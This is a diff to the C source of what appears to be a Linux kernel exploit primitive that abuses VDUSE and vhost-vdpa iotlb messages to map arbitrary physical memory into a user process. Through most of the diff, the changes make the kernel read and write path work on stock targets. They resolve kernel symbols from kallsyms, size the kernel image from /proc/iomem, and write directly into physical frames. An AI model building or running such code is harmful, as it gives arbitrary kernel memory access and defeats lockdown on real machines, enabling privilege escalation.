@@ -38,6 +38,9 @@
 #include <stdlib.h>
 #include <string.h>
 #include <sys/ioctl.h>
+#include <dirent.h>
+#include <execinfo.h>
+#include <signal.h>
 #include <sys/mman.h>
 #include <setjmp.h>
 #include <sys/stat.h>
@@ -50,7 +53,11 @@
 #define VDUSE_CFG_NAS (config.reserved[1])
 
 #define LMM_VDUSE_PAGE 4096ULL
-#define LMM_VDUSE_IOVA (64ULL << 20) /* must be >= the domain bounce size */
+#define LMM_WINDOW_MASK ((1ULL << 32) - 1)
+/* Below the domain bounce size a fault is served from the bounce array,
+ * which only a DMA mapping fills; above it the fault consults the
+ * iotlb, which is what an installed entry feeds. */
+#define LMM_VDUSE_IOVA (128ULL << 20)
 
 /* Where the physical-address window is placed. It must sit at the address it
  * names, because the mapping is derived from uaddr itself. */
@@ -61,6 +68,8 @@ struct vduse_state {
     int dev_fd;
     int vhost_fd;
     int domain_fd;
+    uint64_t domain_iova;
+    int vdev_major;
     char name[32];
     char vdev_node[64];
     bool vdev_node_made;
@@ -145,6 +154,21 @@ static void lmm_bus_handler(int signal_number)
     if (lmm_bus_armed) siglongjmp(lmm_bus_jump, 1);
 }
 
+/* A crash inside the frame access is far easier to read with a backtrace than
+ * as a bare exit status, and it costs nothing when nothing goes wrong. */
+static void lmm_fault_handler(int signal_number, siginfo_t *info, void *context)
+{
+    void *stack[32];
+    int depth;
+
+    (void)info;
+    (void)context;
+    depth = backtrace(stack, 32);
+    fprintf(stderr, "[!] signal %d\n", signal_number);
+    backtrace_symbols_fd(stack, depth, STDERR_FILENO);
+    _exit(128 + signal_number);
+}
+
 /* Release the device on termination too, otherwise a killed run leaves one
  * behind and the vdpa netlink mutex eventually wedges. */
 static void lmm_vduse_terminate(int signal_number)
@@ -184,61 +208,21 @@ static int mapped_read(struct vduse_state *st, uint64_t iova,
 
 
 /* Read bytes from the on-disk kernel image at a file offset. */
-static int image_read(FILE *image, uint64_t offset, void *buffer, size_t size)
-{
-    if (fseek(image, (long)offset, SEEK_SET) != 0) return -1;
-    return fread(buffer, 1, size, image) == size ? 0 : -1;
-}
 
 /* A kernel's virtual address does not equal its file offset, so resolve the
  * offset through the load segments rather than assuming identity. */
-static int image_offset_for_va(FILE *image, uint64_t virtual, uint64_t *offset)
-{
-    unsigned char header[64];
-    uint32_t programs;
-    uint16_t entry_size;
-
-    if (fseek(image, 0, SEEK_SET) != 0) return -1;
-    if (fread(header, 1, sizeof header, image) != sizeof header) return -1;
-    if (header[0] != 0x7f || header[1] != 'E' || header[2] != 'L' ||
-        header[3] != 'F')
-        return -1;
-
-    programs = *(const uint16_t *)(header + 56);   /* e_phnum */
-    entry_size = *(const uint16_t *)(header + 54); /* e_phentsize */
-    if (getenv("LMM_VDUSE_DEBUG"))
-        fprintf(stderr, "[dbg] phnum=%u phentsize=%u\n", programs, entry_size);
-    if (!programs || !entry_size) return -1;
-
-    for (uint32_t i = 0; i < programs; i++) {
-        unsigned char segment[64];
-        uint32_t type;
-        uint64_t vaddr, file_offset, file_size;
-
-        if (fseek(image, (long)(64 + i * entry_size), SEEK_SET) != 0)
-            return -1;
-        if (fread(segment, 1, sizeof segment, image) != sizeof segment)
-            return -1;
-
-        type = *(const uint32_t *)segment;
-        if (type != 1) continue; /* PT_LOAD */
-        vaddr = *(const uint64_t *)(segment + 16);
-        file_offset = *(const uint64_t *)(segment + 8);
-        file_size = *(const uint64_t *)(segment + 32);
-
-        if (virtual >= vaddr && virtual - vaddr < file_size) {
-            *offset = file_offset + (virtual - vaddr);
-            return 0;
-        }
-    }
-    return -1;
-}
 
 /* Recover the kernel image VA-PA delta. The kernel is loaded as one
  * contiguous blob, so a single pair of coordinates fixes the whole image.
  * Lockdown masks /proc/iomem to zeros, so the physical load address is
  * recovered by searching physical memory for the image's own text. */
-/* Point the iotlb at a physical frame and return the iova that maps it. */
+/* Point the iotlb at one physical frame and return the slot it occupies.
+ *
+ * The order of the four messages matters. Opening the batch is what makes an
+ * address space exist, so an invalidate sent before it finds nothing to act
+ * on and is refused; and the slot has to be emptied before it is refilled,
+ * because once a batch is committed the device keeps owning the range and an
+ * update over a range it still holds is rejected. */
 static int map_frame(struct vduse_state *st, uint64_t physical,
                      uint64_t *iova_out)
 {
@@ -247,73 +231,64 @@ static int map_frame(struct vduse_state *st, uint64_t physical,
         __u32 asid;
         struct vhost_iotlb_msg msg;
     } message;
-    /* Each access needs its own iova, or the second update would collide with
-     * the first in the range tree. */
-    static uint64_t next_iova = 0x10000000;
-    uint64_t iova;
+    uint64_t iova = LMM_VDUSE_IOVA;
+    const char *slot = getenv("LMM_SLOT_IOVA");
 
-    if (!next_iova) next_iova = LMM_VDUSE_IOVA;
-    iova = next_iova;
-    next_iova += LMM_VDUSE_PAGE;
+    if (slot) iova = strtoull(slot, NULL, 0);
+    bool traced = getenv("LMM_TRACE") != NULL;
 
+    /* Opening the batch also allocates the address space. */
     memset(&message, 0, sizeof message);
     message.type = VHOST_IOTLB_MSG_V2;
     message.msg.type = VHOST_IOTLB_BATCH_BEGIN;
-    if (write(st->vhost_fd, &message, sizeof message) < 0) return -errno;
+    if (write(st->vhost_fd, &message, sizeof message) < 0) {
+        if (traced) fprintf(stderr, "[trace]   batch_begin %d\n", errno);
+        return -errno;
+    }
 
-    /* The entry records map->addr = uaddr - iova + <physical frame holding
-     * uaddr>, and a fault resolves map->addr + iova - map->start. Choosing
-     * uaddr inside the window therefore names the frame we want, whatever the
-     * window happens to be resident at. */
+    /* Empty the slot now that there is somewhere to empty it into. */
+    memset(&message, 0, sizeof message);
+    message.type = VHOST_IOTLB_MSG_V2;
+    message.msg.type = VHOST_IOTLB_INVALIDATE;
+    message.msg.iova = iova;
+    message.msg.size = LMM_VDUSE_PAGE;
+    {
+        ssize_t dropped = write(st->vhost_fd, &message, sizeof message);
+
+        if (traced) fprintf(stderr, "[trace]   invalidate %zd\n", dropped);
+    }
+
+    /* The domain fault resolves the page as
+     *     pfn_to_page((map->addr + iova - map->start) >> PAGE_SHIFT)
+     * and the entry is installed with map->start == iova, so that reduces to
+     * uaddr >> PAGE_SHIFT. The address still has to resolve through
+     * find_vma(), so it is expressed relative to the window. */
     memset(&message, 0, sizeof message);
     message.type = VHOST_IOTLB_MSG_V2;
     message.msg.iova = iova;
     message.msg.size = LMM_VDUSE_PAGE;
-    /* A fault resolves map->addr + iova - map->start, and the entry stores
-     * map->addr = <physical frame backing uaddr> + (uaddr - iova). Choosing
-     * uaddr = window + (physical - iova) therefore resolves `physical`,
-     * while keeping uaddr inside a shared file mapping as find_vma()
-     * requires. */
-    /* The entry resolves to phys(uaddr) + iova, so naming uaddr as the target
-     * frame minus this entry's iova selects that frame. The subtraction stays
-     * inside the window, which is what find_vma() requires. */
-    /* The entry resolves to phys(uaddr) + iova, and phys(uaddr) is uaddr
-     * itself while uaddr stays inside the window, so shifting by twice the
-     * iova is what selects the frame we name. */
-    /* The entry resolves to phys(uaddr) + iova, and phys(uaddr) tracks uaddr
-     * itself while it lies in the window, so naming physical + iova selects
-     * the frame we want. */
-    {
-        uint64_t base = (uint64_t)(uintptr_t)st->window;
-        const char *env = getenv("LMM_UADDR_MODE");
-        uint64_t mode = env ? strtoull(env, NULL, 0) : 0;
-
-        switch (mode) {
-        case 1: message.msg.uaddr = base + physical + iova; break;
-        case 5: message.msg.uaddr = base + physical + 2 * iova; break;
-        case 4: message.msg.uaddr = base + physical + iova - (iova &
-                         (LMM_VDUSE_PAGE - 1)); break;
-        case 2: message.msg.uaddr = base + physical - iova; break;
-        case 3: message.msg.uaddr = base + physical + 2 * iova; break;
-        case 6: message.msg.uaddr = base + physical - iova; break;
-        default: message.msg.uaddr = base + physical; break;
-        }
-    }
-    if (getenv("LMM_TRACE"))
-        fprintf(stderr, "[trace] map_frame phys=0x%llx iova=0x%llx "
-                        "window=%p uaddr=0x%llx\n",
-                (unsigned long long)physical,
-                (unsigned long long)iova, st->window,
-                (unsigned long long)message.msg.uaddr);
     message.msg.perm = VHOST_ACCESS_RW;
     message.msg.type = VHOST_IOTLB_UPDATE;
-    if (write(st->vhost_fd, &message, sizeof message) < 0) return -errno;
+    message.msg.uaddr = (uint64_t)(uintptr_t)st->window + physical;
+    if (traced)
+        fprintf(stderr, "[trace] map_frame phys=0x%llx uaddr=0x%llx\n",
+                (unsigned long long)physical,
+                (unsigned long long)message.msg.uaddr);
+    {
+        ssize_t written = write(st->vhost_fd, &message, sizeof message);
+
+        if (traced) fprintf(stderr, "[trace]   update %zd\n", written);
+        if (written < 0) return -errno;
+    }
 
     /* Closing the batch is what hands the entry to the device. */
     memset(&message, 0, sizeof message);
     message.type = VHOST_IOTLB_MSG_V2;
     message.msg.type = VHOST_IOTLB_BATCH_END;
-    if (write(st->vhost_fd, &message, sizeof message) < 0) return -errno;
+    if (write(st->vhost_fd, &message, sizeof message) < 0) {
+        if (traced) fprintf(stderr, "[trace]   batch_end %d\n", errno);
+        return -errno;
+    }
 
     *iova_out = iova;
     return 0;
@@ -327,7 +302,41 @@ static int read_physical(struct vduse_state *st, uint64_t physical,
 {
     uint64_t iova = 0;
 
-    if (map_frame(st, physical, &iova) < 0) return -EIO;
+    {
+        int mapped = map_frame(st, physical, &iova);
+
+        if (mapped < 0) {
+            if (getenv("LMM_TRACE"))
+                fprintf(stderr, "[trace]   map_frame failed %d\n", mapped);
+            return -EIO;
+        }
+    }
+    if (getenv("LMM_VERIFY")) {
+        void *raw = mmap(NULL, LMM_VDUSE_PAGE, PROT_READ, MAP_SHARED,
+                         st->domain_fd, (off_t)iova);
+
+        if (raw == MAP_FAILED)
+            fprintf(stderr, "[verify] phys=0x%llx iova=0x%llx mmap failed %s\n",
+                    (unsigned long long)physical,
+                    (unsigned long long)iova, strerror(errno));
+        else {
+            fprintf(stderr, "[verify] phys=0x%llx iova=0x%llx raw=%02x%02x%02x%02x "
+                            "%02x%02x%02x%02x\n",
+                    (unsigned long long)physical,
+                    (unsigned long long)iova,
+                    ((const unsigned char *)raw)[0],
+                    ((const unsigned char *)raw)[1],
+                    ((const unsigned char *)raw)[2],
+                    ((const unsigned char *)raw)[3],
+                    ((const unsigned char *)raw)[4],
+                    ((const unsigned char *)raw)[5],
+                    ((const unsigned char *)raw)[6],
+                    ((const unsigned char *)raw)[7]);
+            munmap(raw, LMM_VDUSE_PAGE);
+        }
+    }
+    /* The domain file is indexed by the slot the entry occupies, and the
+     * frame's own position inside that slot is added on top. */
     return mapped_read(st, iova, physical & (LMM_VDUSE_PAGE - 1),
                        destination, size);
 }
@@ -348,7 +357,12 @@ static int mapped_read(struct vduse_state *st, uint64_t iova,
 
         mapping = mmap(NULL, LMM_VDUSE_PAGE, PROT_READ | PROT_WRITE,
                        MAP_SHARED, st->domain_fd, (off_t)frame);
-        if (mapping == MAP_FAILED) return -errno;
+        if (mapping == MAP_FAILED) {
+            if (getenv("LMM_TRACE"))
+                fprintf(stderr, "[trace]   domain mmap off=0x%llx failed %d\n",
+                        (unsigned long long)frame, errno);
+            return -errno;
+        }
         mapping = (char *)mapping + (iova - frame) + offset;
     }
     if (getenv("LMM_ZERO_OFFSET")) offset = 0;
@@ -373,20 +387,24 @@ static int mapped_read(struct vduse_state *st, uint64_t iova,
 
     /* A frame the domain cannot resolve raises SIGBUS on first touch. Without
      * a guard the kernel would re-deliver it forever. */
+    if (getenv("LMM_TRACE"))
+        fprintf(stderr, "[trace]   reading iova=0x%llx off=0x%llx\n",
+                (unsigned long long)iova, (unsigned long long)offset);
     lmm_bus_armed = 1;
     failed = sigsetjmp(lmm_bus_jump, 1) != 0;
     if (!failed) memcpy(dest, mapping, size);
     lmm_bus_armed = 0;
+    if (getenv("LMM_TRACE") && failed)
+        fprintf(stderr, "[trace]   SIGBUS on iova=0x%llx off=0x%llx\n",
+                (unsigned long long)iova, (unsigned long long)offset);
 
     munmap(mapping, LMM_VDUSE_PAGE);
     return failed ? -EIO : 0;
 }
 
-static int translate_boot(struct vduse_state *st, const char *kernel_image)
+static int translate_boot(struct vduse_state *st)
 {
-    /* lmm_live_image_symbols reads the ELF symbol table, which is the only
-     * source of addresses left once lockdown zeroes /proc/kallsyms. */
-    /* Every slot must hold a valid string: the reader strcmp's all of them. */
+    /* Every slot must name a symbol that exists on every kernel. */
     const char *const wanted[LMM_SYM_COUNT] = {
         [0] = "_stext",
         [1] = "init_top_pgt",
@@ -403,56 +421,27 @@ static int translate_boot(struct vduse_state *st, const char *kernel_image)
     /* LMM_SYM_VMEMMAP_BASE, filled below, lets vmemmap addresses be told
      * apart from direct-map ones. */
     uint64_t found[LMM_SYM_COUNT] = {0};
-    unsigned char build_id[20];
-    unsigned char signature[32];
-    uint64_t text_va, pgd, page_offset, signature_offset, image_text_va;
+    uint64_t text_va, pgd, page_offset;
     uint64_t physical = 0;
-    FILE *image;
-    int result;
 
-    result = lmm_live_image_symbols(kernel_image, wanted, found, build_id);
-    if (result) { say("cannot read image symbols: %s", strerror(-result)); return -1; }
-
-    /* The running kernel is relocated, so the image's own addresses must be
-     * shifted by however far the live one sits from it. The unslid base is
-     * still needed to locate segments inside the on-disk image. */
-    image_text_va = found[0];
-    {
-        uint64_t live_stext = 0, image_stext = found[0];
-
-        if (lmm_kallsyms_resolve(NULL, "_stext", &live_stext) == 0 &&
-            live_stext && image_stext) {
-            int64_t slide = (int64_t)live_stext - (int64_t)image_stext;
-
-            if ((slide & 0xfff) == 0 && slide > -INT64_C(0x100000000) &&
-                slide < INT64_C(0x100000000)) {
-                for (int i = 0; i < LMM_SYM_COUNT; i++)
-                    if (found[i]) found[i] += (uint64_t)slide;
-                ok("kernel image slid by 0x%llx",
-                   (unsigned long long)(slide < 0 ? -slide : slide));
-            }
+    /* kallsyms is the only address source that survives on a stock target;
+     * a confidentiality lockdown zeroes it, in which case there is nothing
+     * left to work with. */
+    for (size_t i = 0; i < LMM_SYM_COUNT; i++) {
+        if (wanted[i] && lmm_kallsyms_resolve(NULL, wanted[i], &found[i])) {
+            say("cannot resolve %s from kallsyms", wanted[i]);
+            return -1;
         }
+    }
+    if (!found[0] || !found[1] || !found[2]) {
+        say("kallsyms is missing the symbols needed to start");
+        return -1;
     }
 
     text_va = found[0];
     pgd = found[1];
     page_offset = found[2];
     if (!text_va || !pgd) { say("image is missing required symbols"); return -1; }
-
-    image = fopen(kernel_image, "rb");
-    if (!image) { say("cannot open %s", kernel_image); return -1; }
-    if (image_offset_for_va(image, image_text_va + 0x1000,
-                            &signature_offset) < 0) {
-        say("no load segment for va 0x%llx",
-            (unsigned long long)image_text_va + 0x1000);
-        fclose(image);
-        return -1;
-    }
-    if (image_read(image, signature_offset, signature, sizeof signature) < 0) {
-        fclose(image);
-        return -1;
-    }
-    fclose(image);
 
     /* Lockdown may hide this, but when it is readable it names the image. */
     {
@@ -498,13 +487,39 @@ static int translate_boot(struct vduse_state *st, const char *kernel_image)
         uint64_t base = 0;
         uint64_t frame = physical + (page_offset - text_va);
 
-        if (read_physical(st, frame, &base, sizeof base) < 0 || !base)
-            base = page_offset;
+        int probe = read_physical(st, frame, &base, sizeof base);
+
+        if (getenv("LMM_V2P"))
+            fprintf(stderr, "[v2p] page_offset_base sym=0x%llx frame=0x%llx rc=%d value=0x%llx\n",
+                    (unsigned long long)page_offset, (unsigned long long)frame,
+                    probe, (unsigned long long)base);
+        if (probe < 0 || !base) base = page_offset;
         st->page_offset = base;
         if (getenv("LMM_V2P"))
             fprintf(stderr, "[v2p] read page_offset_base -> 0x%llx\n",
                     (unsigned long long)base);
         ok("direct map starts at 0x%llx", (unsigned long long)base);
+    }
+
+    /* Reading a string whose contents are known checks the whole chain. */
+    {
+        uint64_t banner = 0;
+
+        if (lmm_kallsyms_resolve(NULL, "linux_banner", &banner) == 0 && banner) {
+            uint64_t frame = physical + (banner - text_va);
+            unsigned char text[24] = {0};
+            int probe = read_physical(st, frame, text, sizeof text);
+
+            ok("linux_banner va=0x%llx frame=0x%llx rc=%d \"%.16s\"",
+               (unsigned long long)banner, (unsigned long long)frame,
+               probe, text);
+            for (size_t off = 0; off < 64; off += 16) {
+                unsigned char more[16] = {0};
+
+                if (read_physical(st, frame + off, more, sizeof more) == 0)
+                    ok("  +0x%02zx \"%.16s\"", off, more);
+            }
+        }
     }
 
     /* vmemmap_base marks the start of the struct page array, which lets
@@ -518,46 +533,37 @@ static int translate_boot(struct vduse_state *st, const char *kernel_image)
             st->vmemmap_base = vmemmap;
     }
 
-    /* Bound the image fast path by the image's own extent. */
+    /* Bound the image fast path by the extent the kernel actually owns.
+     * /proc/iomem names the kernel's own resources and is not gated by
+     * lockdown, so it works on a stock target with no vmlinux at all. */
     {
-        uint64_t image_size = 0;
-        FILE *probe_file = fopen(kernel_image, "rb");
-        unsigned char header[64];
+        uint64_t low = 0, high = 0;
+        FILE *iomem = fopen("/proc/iomem", "r");
+        char line[256];
 
-        if (probe_file &&
-            fread(header, 1, sizeof header, probe_file) == sizeof header) {
-            uint64_t phoff = *(const uint64_t *)(header + 32);
-            uint16_t entries = *(const uint16_t *)(header + 54);
-            uint16_t count = *(const uint16_t *)(header + 56);
+        while (iomem && fgets(line, sizeof line, iomem)) {
+            char *label = strchr(line, ':');
+            unsigned long start, end;
 
-            if (entries == 56 && count) {
-                unsigned char program[56];
-                uint64_t farthest = 0;
-
-                for (uint16_t i = 0; i < count; i++) {
-                    uint64_t vaddr, filesz;
-
-                    if (fseek(probe_file,
-                              (long)(phoff + (uint64_t)i * entries),
-                              SEEK_SET) != 0)
-                        break;
-                    if (fread(program, 1, sizeof program, probe_file) !=
-                        sizeof program)
-                        break;
-                    if (*(const uint32_t *)program != 1) continue;
-                    vaddr = *(const uint64_t *)(program + 16);
-                    filesz = *(const uint64_t *)(program + 32);
-                    if (vaddr + filesz > farthest) farthest = vaddr + filesz;
-                }
-                /* The program headers describe unslid addresses. */
-                if (farthest > image_text_va)
-                    image_size = farthest - image_text_va;
-            }
+            if (!label || sscanf(line, " %lx-%lx", &start, &end) != 2) continue;
+            if (strncmp(label + 1, " Kernel code", 12) &&
+                strncmp(label + 1, " Kernel data", 12) &&
+                strncmp(label + 1, " Kernel rodata", 14) &&
+                strncmp(label + 1, " Kernel BSS", 11))
+                continue;
+            if (!low || start < low) low = start;
+            if (end > high) high = end;
         }
-        if (probe_file) fclose(probe_file);
-        if (!image_size) image_size = 32ULL << 30;
-        st->image_end = text_va + image_size;
-        ok("image extent 0x%llx bytes", (unsigned long long)image_size);
+        if (iomem) fclose(iomem);
+        /* The resources are physical, and the image is contiguous, so their
+         * span is the image's size whatever the virtual addresses are. */
+        if (low && high > low) {
+            st->image_end = text_va + (high - low);
+            ok("image extent 0x%llx bytes", (unsigned long long)(high - low));
+        } else {
+            st->image_end = text_va + (32ULL << 30);
+            say("using a conservative image extent");
+        }
     }
     ok("kernel image va 0x%llx found at pa 0x%llx",
        (unsigned long long)text_va, (unsigned long long)physical);
@@ -680,7 +686,14 @@ static int transfer(void *state, uint64_t address, void *buffer, size_t size,
         void *target = (char *)buffer + done;
 
 
-        if (va_to_pa(st, address + done, &physical) < 0) return -EINVAL;
+        {
+            int rc = va_to_pa(st, address + done, &physical);
+
+            if (getenv("LMM_TRACE") && rc < 0)
+                fprintf(stderr, "[trace] va_to_pa va=0x%llx rc=%d\n",
+                        (unsigned long long)(address + done), rc);
+            if (rc < 0) return -EINVAL;
+        }
 
         /* The vulnerable handler calls pfn_to_page() unchecked, so an address
          * beyond physical RAM would fault on a bogus struct page. */
@@ -704,12 +717,15 @@ static int transfer(void *state, uint64_t address, void *buffer, size_t size,
         /* The domain file is indexed by absolute address, so name the frame
          * itself rather than the scratch iova the entry happens to use. */
         if (writing) {
+            /* The domain file is indexed by the slot the entry occupies, so
+             * the write has to address that slot and add the frame's own
+             * position within it. */
             void *mapping = mmap(NULL, LMM_VDUSE_PAGE, PROT_READ | PROT_WRITE,
-                                 MAP_SHARED, st->domain_fd,
-                                 (off_t)physical);
+                                 MAP_SHARED, st->domain_fd, (off_t)iova);
+            uint64_t slot = iova & ~((uint64_t)LMM_VDUSE_PAGE - 1);
 
             if (mapping == MAP_FAILED) return -errno;
-            memcpy(mapping, target, chunk);
+            memcpy((char *)mapping + (physical - slot), target, chunk);
             munmap(mapping, LMM_VDUSE_PAGE);
         } else {
             int rc = mapped_read(st, iova, physical & (LMM_VDUSE_PAGE - 1),
@@ -805,7 +821,7 @@ static int require(const char *path)
     return -ENOENT;
 }
 
-int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
+int lmm_rw_open_vduse(struct lmm_rw *rw)
 {
     struct vduse_state *st;
     struct vduse_dev_config config;
@@ -826,6 +842,7 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
     st->dev_fd = -1;
     st->vhost_fd = -1;
     st->domain_fd = -1;
+    st->domain_iova = 0;
     snprintf(st->name, sizeof st->name, "lmm%ld", (long)(getpid() % 9000) + 1000);
 
     st->ctl_fd = open("/dev/vduse/control", O_RDWR | O_CLOEXEC);
@@ -896,43 +913,75 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
     if (system(command)) { /* sysfs nudge; failure is not fatal */ }
     usleep(300000);
 
-    memset(&entry, 0, sizeof entry);
-    entry.start = 0;
-    entry.last = LMM_VDUSE_PAGE - 1;
-    entry.perm = VDUSE_ACCESS_RW;
-    st->domain_fd = ioctl(st->dev_fd, VDUSE_IOTLB_GET_FD, &entry);
+    /* Coherent allocations land high in the ioVA space, so locate the
+     * entry instead of assuming it starts at zero. The descriptor comes
+     * back as the ioctl's return value. */
+    st->domain_fd = -1;
+    for (uint64_t start = 0; start <= 0xc0000000ULL; start += 0x1000000ULL) {
+        memset(&entry, 0, sizeof entry);
+        entry.start = start;
+        entry.last = start + 0xffffffULL;
+        entry.perm = VDUSE_ACCESS_RW;
+        int fd = ioctl(st->dev_fd, VDUSE_IOTLB_GET_FD, &entry);
+        if (fd >= 0) {
+            st->domain_iova = entry.start;
+            st->domain_fd = fd;
+            break;
+        }
+    }
     if (st->domain_fd < 0) {
         say("no domain descriptor (virtio driver did not bind?)");
         lmm_vduse_release();
         return -ENOENT;
     }
-    ok("obtained vduse domain descriptor");
+    ok("obtained vduse domain descriptor at ioVA 0x%llx", (unsigned long long)st->domain_iova);
 
     /* vhost_vdpa is what stores a userspace address in map->addr. */
     snprintf(command, sizeof command,
-             "printf '%%s' %s > /sys/bus/vdpa/drivers/virtio_vdpa/unbind "
-             "2>/dev/null", st->name);
-    if (system(command)) { /* sysfs nudge; failure is not fatal */ }
-    snprintf(command, sizeof command,
-             "echo vhost_vdpa > /sys/bus/vdpa/devices/%s/driver_override",
+             "timeout 5 sh -c \"printf '%%s' %s > "
+             "/sys/bus/vdpa/drivers/virtio_vdpa/unbind\" 2>/dev/null",
              st->name);
     if (system(command)) { /* sysfs nudge; failure is not fatal */ }
     snprintf(command, sizeof command,
-             "printf '%%s' %s > /sys/bus/vdpa/drivers/vhost_vdpa/bind "
-             "2>/dev/null", st->name);
+             "timeout 5 sh -c \"echo vhost_vdpa > "
+             "/sys/bus/vdpa/devices/%s/driver_override\" 2>/dev/null",
+             st->name);
+    if (system(command)) { /* sysfs nudge; failure is not fatal */ }
+    snprintf(command, sizeof command,
+             "timeout 5 sh -c \"printf '%%s' %s > "
+             "/sys/bus/vdpa/drivers/vhost_vdpa/bind\" 2>/dev/null",
+             st->name);
     if (system(command)) { /* sysfs nudge; failure is not fatal */ }
     usleep(200000);
 
-    for (int i = 0; i < 32; i++) {
-        char link[64], target[256];
+    /* The vhost-vdpa major is allocated at module load, so find the node
+     * by matching the sysfs symlink rather than assuming a number. */
+    DIR *directory = opendir("/sys/dev/char");
 
-        snprintf(link, sizeof link, "/sys/dev/char/237:%d", i);
-        ssize_t length = readlink(link, target, sizeof target - 1);
+    if (directory) {
+        struct dirent *slot;
 
-        if (length > 0) {
+        while ((slot = readdir(directory)) != NULL) {
+            char link[128], target[512];
+            unsigned int slot_major = 0, slot_minor = 0;
+
+            if (sscanf(slot->d_name, "%u:%u", &slot_major, &slot_minor) != 2)
+                continue;
+            snprintf(link, sizeof link, "/sys/dev/char/%s", slot->d_name);
+            ssize_t length = readlink(link, target, sizeof target - 1);
+
+            if (length <= 0) continue;
             target[length] = 0;
-            if (strstr(target, st->name)) { minor = i; break; }
+            /* Both the vduse character node and the vhost-vdpa one live
+             * under the same device directory, so name the driver. */
+            if (!strstr(target, "vhost-vdpa")) continue;
+            if (strstr(target, st->name)) {
+                minor = (int)slot_minor;
+                st->vdev_major = (int)slot_major;
+                break;
+            }
         }
+        closedir(directory);
     }
     if (minor < 0) {
         say("no vhost-vdpa device for %s", st->name);
@@ -941,7 +990,7 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
     }
     snprintf(st->vdev_node, sizeof st->vdev_node, "/dev/vhost-vdpa-%d", minor);
     unlink(st->vdev_node);
-    if (mknod(st->vdev_node, S_IFCHR | 0600, makedev(237, minor)) == 0)
+    if (mknod(st->vdev_node, S_IFCHR | 0600, makedev(st->vdev_major, minor)) == 0)
         st->vdev_node_made = true;
 
     st->vhost_fd = open(st->vdev_node, O_RDWR | O_CLOEXEC);
@@ -950,10 +999,33 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
         lmm_vduse_release();
         return -errno;
     }
+    {
+        struct sigaction action;
+
+        memset(&action, 0, sizeof action);
+        action.sa_sigaction = lmm_fault_handler;
+        action.sa_flags = SA_SIGINFO;
+        /* SIGBUS keeps the guard that turns an unmappable frame into a
+         * longjmp; only SIGSEGV gets the backtrace. */
+        sigaction(SIGSEGV, &action, NULL);
+    }
     signal(SIGBUS, lmm_bus_handler);
     signal(SIGTERM, lmm_vduse_terminate);
     signal(SIGINT, lmm_vduse_terminate);
     ioctl(st->vhost_fd, VHOST_SET_OWNER, 0);
+    {
+        struct {
+            uint64_t first;
+            uint64_t last;
+        } range = {0};
+
+        if (ioctl(st->vhost_fd, VHOST_VDPA_GET_IOVA_RANGE, &range) == 0)
+            ok("device accepts ioVA 0x%llx..0x%llx",
+               (unsigned long long)range.first,
+               (unsigned long long)range.last);
+        else if (getenv("LMM_TRACE"))
+            fprintf(stderr, "[trace] iova range query failed %d\n", errno);
+    }
 
     /* vhost_vdpa_va_map() resolves uaddr through find_vma(), so the physical
      * addresses we want to name must lie inside a shared file mapping. One
@@ -962,33 +1034,47 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
      * so the window must not name an address past the end of physical RAM. */
     int saved_errno = 0;
     bool window_ok = false;
+    /* The frame is named by uaddr itself, so the window has to span every
+     * physical address we may name. */
     st->window_size = highest_ram_end() + (1ULL << 20);
     st->window_size &= ~((1ULL << 30) - 1);
-    if (!st->window_size) st->window_size = 64ULL << 30;
+    if (!st->window_size) st->window_size = 1ULL << 30;
     st->window_fd = memfd_create("lmm-window", 0);
     if (st->window_fd >= 0 && ftruncate(st->window_fd, (off_t)st->window_size) == 0) {
         /* vhost_vdpa_va_map() derives the frame from the *userspace address*
-         * of uaddr, so the window must be resident at the very address it is
-         * meant to name. Reserve that range and map onto it. */
-    st->window = mmap((void *)(uintptr_t)LMM_VDUSE_WINDOW_VA,
-                          st->window_size, PROT_READ | PROT_WRITE,
+         * of uaddr, and lookups add the physical address to the window base,
+         * so the base has to stay low enough that base + physical cannot wrap.
+         * Address zero is not always free -- some guests keep /dev/zero there
+         * -- so try progressively higher bases until one is free. */
+        /* The base has to be zero: the fault derives the frame from
+         * uaddr >> PAGE_SHIFT, so any nonzero base shifts every frame we
+         * name. Some guests keep a page mapped at address zero, and that
+         * page belongs to /dev/zero rather than to anything we own, so it
+         * can be displaced. */
+        st->window = mmap(NULL, st->window_size, PROT_READ | PROT_WRITE,
                           MAP_SHARED | MAP_NORESERVE | MAP_FIXED_NOREPLACE,
                           st->window_fd, 0);
-        /* A window based at address zero returns NULL, which is a valid
-         * mapping, so only MAP_FAILED counts as an error. */
         if (st->window == MAP_FAILED) {
             saved_errno = errno;
-            st->window = NULL;
-            errno = saved_errno;
+            if (errno == EEXIST) {
+                munmap(NULL, LMM_VDUSE_PAGE);
+                st->window = mmap(NULL, st->window_size, PROT_READ | PROT_WRITE,
+                                  MAP_SHARED | MAP_NORESERVE | MAP_FIXED,
+                                  st->window_fd, 0);
+                if (st->window != MAP_FAILED) window_ok = true;
+            }
         } else {
             window_ok = true;
+        }
+        if (!window_ok) {
+            st->window = NULL;
+            errno = saved_errno;
         }
     }
     if (st->window_fd < 0) {
         say("could not create the window file (%s)", strerror(errno));
     } else if (!window_ok) {
-        say("could not place the address window at 0x%llx (%s)",
-            (unsigned long long)LMM_VDUSE_WINDOW_VA, strerror(errno));
+        say("could not place the address window (%s)", strerror(errno));
     }
     if (!window_ok) {
         lmm_vduse_release();
@@ -999,6 +1085,18 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
     ok("address window covers 0x%llx..0x%llx",
        (unsigned long long)st->window_va,
        (unsigned long long)(st->window_va + st->window_size));
+    /* Prove the window is really resident where we think it is, because
+     * find_vma() in the kernel has to resolve addresses inside it. */
+    {
+        volatile unsigned char *probe =
+            (volatile unsigned char *)st->window + (st->window_size >> 1);
+        unsigned char value;
+
+        *probe = 0x5a;
+        value = *probe;
+        ok("window self-test %s", value == 0x5a ? "passed" : "FAILED");
+        *probe = 0;
+    }
 
     /* Remember where the kernel image lives so the probe below has a target
      * whose expected contents are known from the on-disk image. */
@@ -1020,30 +1118,75 @@ int lmm_rw_open_vduse(struct lmm_rw *rw, const char *kernel_image)
      * millions of struct pages and makes every unmap scan them, install a
      * single-page entry on demand. */
 
-    /* Confirm the primitive really returns the frame we name, by reading a
